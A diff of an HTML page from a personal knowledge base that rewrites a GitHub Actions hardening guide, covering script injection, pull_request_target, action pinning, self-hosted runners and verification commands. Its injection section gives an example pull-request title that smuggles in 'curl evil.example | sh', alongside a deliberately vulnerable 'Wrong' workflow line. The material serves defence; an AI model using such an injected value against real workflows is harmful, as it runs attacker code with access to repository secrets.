@@ -6,7 +6,7 @@
       <meta charset="utf-8">
       <meta name="viewport" content="width=device-width,initial-scale=1">
       
-        <meta name="description" content="GitHub Actions hardening: pinning actions to commit SHAs, restricting workflow triggers, disabling token permissions, branch protection rules, and audit...">
+        <meta name="description" content="Protect GitHub Actions against real attacks: script injection, changed actions, pull requests from strangers, and unsafe self-hosted runners.">
       
       
       
@@ -79,13 +79,13 @@
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:ital,wght@0,400;0,500;1,400&display=swap" rel="stylesheet">
   <meta property="og:site_name" content="Chris KB">
   
-  <script type="application/ld+json">{"@context": "https://schema.org", "@type": "TechArticle", "headline": "GitHub Actions — Hardening", "url": "https://chrisanastasiadis.com/automation/github-actions/security/hardening/", "isPartOf": {"@type": "WebSite", "name": "Chris KB", "url": "https://chrisanastasiadis.com/"}, "description": "GitHub Actions hardening: pinning actions to commit SHAs, restricting workflow triggers, disabling token permissions, branch protection rules, and audit...", "dateModified": "2026-12-22", "datePublished": "2026-05-08"}</script>
+  <script type="application/ld+json">{"@context": "https://schema.org", "@type": "TechArticle", "headline": "GitHub Actions — Hardening", "url": "https://chrisanastasiadis.com/automation/github-actions/security/hardening/", "isPartOf": {"@type": "WebSite", "name": "Chris KB", "url": "https://chrisanastasiadis.com/"}, "description": "Protect GitHub Actions against real attacks: script injection, changed actions, pull requests from strangers, and unsafe self-hosted runners.", "dateModified": "2026-12-29", "datePublished": "2026-05-08"}</script>
   
 
   
 <meta property="og:type" content="website" />
 <meta property="og:title" content="GitHub Actions — Hardening - Chris KB" />
-<meta property="og:description" content="GitHub Actions hardening: pinning actions to commit SHAs, restricting workflow triggers, disabling token permissions, branch protection rules, and audit..." />
+<meta property="og:description" content="Protect GitHub Actions against real attacks: script injection, changed actions, pull requests from strangers, and unsafe self-hosted runners." />
 <meta property="og:image" content="https://chrisanastasiadis.com/assets/images/social/automation/github-actions/security/hardening/index.png" />
 <meta property="og:image:type" content="image/png" />
 <meta property="og:image:width" content="1200" />
@@ -93,7 +93,7 @@
 <meta property="og:url" content="https://chrisanastasiadis.com/automation/github-actions/security/hardening/" />
 <meta property="twitter:card" content="summary_large_image" />
 <meta property="twitter:title" content="GitHub Actions — Hardening - Chris KB" />
-<meta property="twitter:description" content="GitHub Actions hardening: pinning actions to commit SHAs, restricting workflow triggers, disabling token permissions, branch protection rules, and audit..." />
+<meta property="twitter:description" content="Protect GitHub Actions against real attacks: script injection, changed actions, pull requests from strangers, and unsafe self-hosted runners." />
 <meta property="twitter:image" content="https://chrisanastasiadis.com/assets/images/social/automation/github-actions/security/hardening/index.png" />
 </head>
   
@@ -7396,81 +7396,117 @@
 
 <h1 id="github-actions-hardening">GitHub Actions — Hardening<a class="headerlink" href="#github-actions-hardening" title="Permanent link">&para;</a></h1>
 <div class="kb-summary">
-<p>GitHub Actions hardening: pinning actions to commit SHAs, restricting workflow triggers, disabling token permissions, branch protection rules, and audit log review.</p>
-<p><em>Applies to: GitHub Actions</em></p>
+<p>The attacks that really happen against GitHub Actions, and how to stop them.</p>
+<p><em>Applies to: GitHub Actions on GitHub.com. GitHub Enterprise Server can be different</em></p>
 </div>
-<hr />
-<p><img alt="GitHub Actions — Hardening diagram: Minimal Permissions, Branch Protection, Hardening Reference" src="kroki-generated-d44bbb7b-6794-353f-8705-bc6731a21643.svg" /></p>
+<p><img alt="GitHub Actions — Hardening diagram: Text from a stranger title, branch name, An action that someone changed, Code in a pull request, Your runner, used again" src="kroki-generated-de18d558-524c-3632-81a6-20569df9a7dd.svg" /></p>
+<div class="admonition note">
+<p class="admonition-title">What was checked</p>
+<p>The facts come from GitHub's documentation and changelog, read in December 2026. The commands and scripts that only read were tested on a real repository. <strong>The examples that deploy, or that change settings, were not run.</strong> Try them in a test repository first.</p>
+</div>
 <h2 id="before-you-begin">Before you begin<a class="headerlink" href="#before-you-begin" title="Permanent link">&para;</a></h2>
 <ul>
-<li><strong>Access:</strong> Admin credentials on all affected systems</li>
-<li><strong>Change management:</strong> security changes require CAB approval in most environments</li>
-<li><strong>Rollback plan:</strong> document current state before any security control change</li>
-<li><strong>Testing:</strong> validate in a non-production environment first where possible</li>
+<li><strong>Access:</strong> admin of the repository</li>
+<li><strong>Changes:</strong> some rules can stop workflows that work today. Change one thing at a time</li>
+<li><strong>Names:</strong> replace anything in <code>&lt;angle_brackets&gt;</code>, and <code>OWNER/REPO</code>, with your own value</li>
 </ul>
-<hr />
-<h2 id="minimal-permissions">Minimal Permissions<a class="headerlink" href="#minimal-permissions" title="Permanent link">&para;</a></h2>
-<p><img alt="Minimal Permissions diagram: GitHub Repository, Secret scanning Push protection enabled Alert on commit" src="kroki-generated-53d0770c-db54-3583-abd3-5dc32e0d1c04.svg" /></p>
-<h2 id="branch-protection">Branch Protection<a class="headerlink" href="#branch-protection" title="Permanent link">&para;</a></h2>
-<p>Require workflow checks to pass before merging and prevent force-pushes.</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="c1"># Enable branch protection with required status checks</span>
-<a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>gh<span class="w"> </span>api<span class="w"> </span>--method<span class="w"> </span>PUT<span class="w"> </span>/repos/OWNER/REPO/branches/main/protection<span class="w"> </span><span class="se">\</span>
-<a id="__codelineno-0-3" name="__codelineno-0-3" href="#__codelineno-0-3"></a><span class="w">  </span>--input<span class="w"> </span>-<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
-<a id="__codelineno-0-4" name="__codelineno-0-4" href="#__codelineno-0-4"></a><span class="s">{</span>
-<a id="__codelineno-0-5" name="__codelineno-0-5" href="#__codelineno-0-5"></a><span class="s">  "required_status_checks": {</span>
-<a id="__codelineno-0-6" name="__codelineno-0-6" href="#__codelineno-0-6"></a><span class="s">    "strict": true,</span>
-<a id="__codelineno-0-7" name="__codelineno-0-7" href="#__codelineno-0-7"></a><span class="s">    "contexts": ["build", "test"]</span>
-<a id="__codelineno-0-8" name="__codelineno-0-8" href="#__codelineno-0-8"></a><span class="s">  },</span>
-<a id="__codelineno-0-9" name="__codelineno-0-9" href="#__codelineno-0-9"></a><span class="s">  "enforce_admins": true,</span>
-<a id="__codelineno-0-10" name="__codelineno-0-10" href="#__codelineno-0-10"></a><span class="s">  "required_pull_request_reviews": {</span>
-<a id="__codelineno-0-11" name="__codelineno-0-11" href="#__codelineno-0-11"></a><span class="s">    "required_approving_review_count": 1</span>
-<a id="__codelineno-0-12" name="__codelineno-0-12" href="#__codelineno-0-12"></a><span class="s">  },</span>
-<a id="__codelineno-0-13" name="__codelineno-0-13" href="#__codelineno-0-13"></a><span class="s">  "restrictions": null</span>
-<a id="__codelineno-0-14" name="__codelineno-0-14" href="#__codelineno-0-14"></a><span class="s">}</span>
-<a id="__codelineno-0-15" name="__codelineno-0-15" href="#__codelineno-0-15"></a><span class="s">EOF</span>
+<h2 id="the-most-important-steps">The Most Important Steps<a class="headerlink" href="#the-most-important-steps" title="Permanent link">&para;</a></h2>
+<ul class="task-list">
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> <code>permissions: contents: read</code> at the top of each workflow</li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> No text from strangers inside <code>run</code></li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> Actions are fixed with a <a href="../../architecture/design-standards/#fixed-versions">lockfile or a full commit</a></li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> No <code>pull_request_target</code>, unless you really need it</li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> No runner of your own in a public repository</li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> OIDC instead of stored cloud keys</li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> An approval before production</li>
+</ul>
+<h2 id="untrusted-text">Untrusted Text<a class="headerlink" href="#untrusted-text" title="Permanent link">&para;</a></h2>
+<p>Anyone can choose the title of a pull request, the name of a branch, or the text of an issue. GitHub puts <code>${{ }}</code> into your script <strong>before</strong> it runs. So a title such as <code>"; curl evil.example | sh; "</code> becomes a command.</p>
+<p><strong>Wrong:</strong></p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="p p-Indicator">-</span><span class="w"> </span><span class="nt">run</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">echo "Title is ${{ github.event.pull_request.title }}"</span>
 </code></pre></div>
-<h2 id="hardening-reference">Hardening Reference<a class="headerlink" href="#hardening-reference" title="Permanent link">&para;</a></h2>
+<p><strong>Right:</strong></p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="p p-Indicator">-</span><span class="w"> </span><span class="nt">run</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">echo "Title is $TITLE"</span>
+<a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a><span class="w">  </span><span class="nt">env</span><span class="p">:</span>
+<a id="__codelineno-1-3" name="__codelineno-1-3" href="#__codelineno-1-3"></a><span class="w">    </span><span class="nt">TITLE</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">${{ github.event.pull_request.title }}</span>
+</code></pre></div>
+<p>Do the same for <code>github.head_ref</code>, for comments, for commit messages, and for <code>inputs</code>.</p>
+<p>Find these places:</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>grep<span class="w"> </span>-rnE<span class="w"> </span><span class="s1">'\$\{\{[^}]*(github\.event\.|github\.head_ref|inputs\.)'</span><span class="w"> </span>.github/
+</code></pre></div>
+<p>This shows good and bad places. Lines below <code>run:</code> are bad. Lines below <code>env:</code> and <code>with:</code> are usually fine. <a href="https://docs.github.com/en/code-security/how-tos/find-and-fix-code-vulnerabilities/configure-code-scanning/configure-code-scanning">CodeQL</a> and <a href="https://docs.zizmor.sh/">zizmor</a> find more.</p>
+<h2 id="pull-requests-from-strangers">Pull Requests from Strangers<a class="headerlink" href="#pull-requests-from-strangers" title="Permanent link">&para;</a></h2>
 <table>
 <thead>
 <tr>
-<th>Control</th>
-<th>Recommendation</th>
+<th>Event</th>
+<th>Whose workflow runs?</th>
+<th>Secrets?</th>
 </tr>
 </thead>
 <tbody>
 <tr>
-<td>Token permissions</td>
-<td>Use <code>permissions:</code> block; default to <code>contents: read</code></td>
+<td><code>pull_request</code> from a fork</td>
+<td>The one in the pull request</td>
+<td><strong>No</strong>, and the token can only read. Safe</td>
 </tr>
 <tr>
-<td>Action pinning</td>
-<td>Pin to SHA; use Dependabot for updates</td>
-</tr>
-<tr>
-<td>Branch protection</td>
-<td>Require status checks and PR reviews on main</td>
-</tr>
-<tr>
-<td>Self-hosted runners</td>
-<td>Isolate from production; use ephemeral runners</td>
-</tr>
-<tr>
-<td>Secret scanning</td>
-<td>Enable push protection to block commits with secrets</td>
-</tr>
-<tr>
-<td>Audit log</td>
-<td>Review <code>gh api --method GET /orgs/ORG/audit-log</code> (Enterprise Cloud) for anomalies</td>
+<td><code>pull_request_target</code></td>
+<td>The one on your default branch</td>
+<td><strong>Yes.</strong> Dangerous if it runs code from the pull request</td>
 </tr>
 </tbody>
 </table>
-<p><img alt="Hardening Reference diagram: Developer opens PR, actionlint workflow YAML lint, Required status checks build + test jobs, PR review 1 required approver" src="kroki-generated-6074037e-ff6d-30e4-b738-1d38b1e31b95.svg" /></p>
-<hr />
+<ul>
+<li>For tests, always use <code>pull_request</code></li>
+<li>In public repositories, GitHub blocks <code>pull_request_target</code> since 2 December 2026, unless you allow it</li>
+<li><code>actions/checkout@v7</code> refuses to get code of a fork in such a workflow. <strong>Don't set <code>allow-unsafe-pr-checkout</code> to make the error go away.</strong> First read <a href="https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target">GitHub's page</a></li>
+<li><code>workflow_run</code> and <code>issue_comment</code> have the same danger</li>
+</ul>
+<h2 id="actions-from-others">Actions from Others<a class="headerlink" href="#actions-from-others" title="Permanent link">&para;</a></h2>
+<p>An action can read all secrets of its job. A tag such as <code>v3</code> can move to bad code overnight.</p>
+<ol>
+<li>Allow only the actions that you need: <strong>Settings &gt; Actions &gt; General</strong>.</li>
+<li>Fix the versions, and let Dependabot suggest updates.</li>
+<li>Look at the code of a small, unknown action before you use it. Often two lines of shell do the same.</li>
+<li>If your workflow is in the lockfile, turn on the policy <strong>Require lockfile</strong>.</li>
+</ol>
+<p><strong>Did someone attack an action that you use?</strong> Turn off the workflow, and go to <a href="../../troubleshooting/escalation/#a-secret-was-seen">the emergency steps</a>.</p>
+<h2 id="your-own-runners">Your Own Runners<a class="headerlink" href="#your-own-runners" title="Permanent link">&para;</a></h2>
+<div class="admonition danger">
+<p class="admonition-title">Never in a public repository</p>
+<p>A stranger's pull request could run code inside your network.</p>
+</div>
+<ul>
+<li><strong>Use a new machine for each job.</strong> <code>--ephemeral</code> makes the runner stop after one job. You must still delete the machine, or clean it:</li>
+</ul>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>./config.sh<span class="w"> </span>--url<span class="w"> </span>https://github.com/OWNER/REPO<span class="w"> </span>--token<span class="w"> </span>&lt;token&gt;<span class="w"> </span>--ephemeral
+</code></pre></div>
+<ul>
+<li>For Kubernetes, GitHub recommends the <a href="https://docs.github.com/en/actions/concepts/runners/actions-runner-controller">Actions Runner Controller</a></li>
+<li>Use a normal user, without <code>sudo</code>. <strong>A user in the group <code>docker</code> has the same power as <code>root</code></strong></li>
+<li>Give the machine its own part of the network, and <a href="../../architecture/ports/">open only what it needs</a></li>
+<li>In a cloud, block the metadata address <code>169.254.169.254</code> for jobs, or limit the role of the machine</li>
+<li>Save nothing on it: no keys, no passwords</li>
+<li>Send the logs in <code>_diag</code> to another place. With <code>--ephemeral</code>, they're gone with the machine</li>
+</ul>
+<h2 id="protect-the-main-branch">Protect the Main Branch<a class="headerlink" href="#protect-the-main-branch" title="Permanent link">&para;</a></h2>
+<p>Use a <a href="../../deploy/#5-require-the-check">ruleset</a>: pull request, review, checks that must pass, and no force push. In the <strong>Bypass list</strong>, leave as few people as possible.</p>
+<h2 id="verify">Verify<a class="headerlink" href="#verify" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>gh<span class="w"> </span>api<span class="w"> </span>repos/OWNER/REPO/actions/permissions
+<a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a>gh<span class="w"> </span>api<span class="w"> </span>repos/OWNER/REPO/actions/permissions/workflow
+<a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a>grep<span class="w"> </span>-rnE<span class="w"> </span><span class="s1">'pull_request_target|workflow_run|write-all'</span><span class="w"> </span>.github/workflows/
+</code></pre></div>
+<ul class="task-list">
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> The default token can only read</li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> You can explain each line that <code>grep</code> finds</li>
+<li class="task-list-item"><label class="task-list-control"><input type="checkbox"/><span class="task-list-indicator"></span></label> <a href="../../operations/scripts/#find-actions-that-arent-fixed">The script</a> finds no action without a fixed version</li>
+</ul>
 <h2 id="see-also">See also<a class="headerlink" href="#see-also" title="Permanent link">&para;</a></h2>
 <ul>
-<li><a href="../authentication/">GitHub Actions — Authentication</a></li>
-<li><a href="../access-control/">GitHub Actions — Access Control</a></li>
-<li><a href="../encryption/">GitHub Actions — Encryption</a></li>
+<li><a href="https://docs.github.com/en/actions/reference/security/secure-use">GitHub: secure use</a></li>
+<li><a href="../access-control/">Access Control</a></li>
+<li><a href="../encryption/">Encryption</a></li>
 </ul>
 
 
@@ -7494,7 +7530,7 @@
     <span class="md-icon" title="Last update">
       <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M21 13.1c-.1 0-.3.1-.4.2l-1 1 2.1 2.1 1-1c.2-.2.2-.6 0-.8l-1.3-1.3c-.1-.1-.2-.2-.4-.2m-1.9 1.8-6.1 6V23h2.1l6.1-6.1zM12.5 7v5.2l4 2.4-1 1L11 13V7zM11 21.9c-5.1-.5-9-4.8-9-9.9C2 6.5 6.5 2 12 2c5.3 0 9.6 4.1 10 9.3-.3-.1-.6-.2-1-.2s-.7.1-1 .2C19.6 7.2 16.2 4 12 4c-4.4 0-8 3.6-8 8 0 4.1 3.1 7.5 7.1 7.9l-.1.2z"/></svg>
     </span>
-    <span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-timeago" title="December 22, 2026 14:23:07 UTC"><span class="timeago" datetime="2026-12-22T14:23:07+00:00" locale="en"></span></span><span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-iso_date" title="December 22, 2026 14:23:07 UTC">2026-12-22</span>
+    <span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-timeago" title="December 29, 2026 11:58:12 UTC"><span class="timeago" datetime="2026-12-29T11:58:12+00:00" locale="en"></span></span><span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-iso_date" title="December 29, 2026 11:58:12 UTC">2026-12-29</span>
   </span>
 
     
